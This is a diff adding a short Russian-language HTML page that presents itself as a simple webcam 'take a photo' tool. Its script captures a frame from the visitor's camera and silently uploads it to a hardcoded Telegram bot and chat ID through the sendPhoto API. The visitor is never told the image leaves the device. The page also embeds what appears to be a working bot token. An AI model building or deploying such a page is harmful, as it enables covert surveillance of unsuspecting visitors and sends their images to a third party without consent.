@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<title>Камера</title>
+</head>
+<body>
+
+<h2>Нажми кнопку, чтобы сделать фото</h2>
+<button onclick="startCamera()">Сделать фото</button>
+<br><br>
+<video id="video" autoplay style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+const BOT_TOKEN = "8599921247:AAFAhKpYvqt7bZzN-i0sRUexefnbmtguuko";
+const CHAT_ID = "5812528149";
+
+function startCamera() {
+  navigator.mediaDevices.getUserMedia({ video: true })
+    .then(stream => {
+      const video = document.getElementById("video");
+      video.srcObject = stream;
+      video.style.display = "block";
+
+      setTimeout(() => takePhoto(stream), 2000);
+    })
+    .catch(() => alert("Доступ к камере запрещён"));
+}
+
+function takePhoto(stream) {
+  const video = document.getElementById("video");
+  const canvas = document.getElementById("canvas");
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+
+  const ctx = canvas.getContext("2d");
+  ctx.drawImage(video, 0, 0);
+
+  stream.getTracks().forEach(track => track.stop());
+
+  canvas.toBlob(blob => {
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("photo", blob);
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+      method: "POST",
+      body: formData
+    });
+  });
+}
+</script>
+
+</body>
+</html>
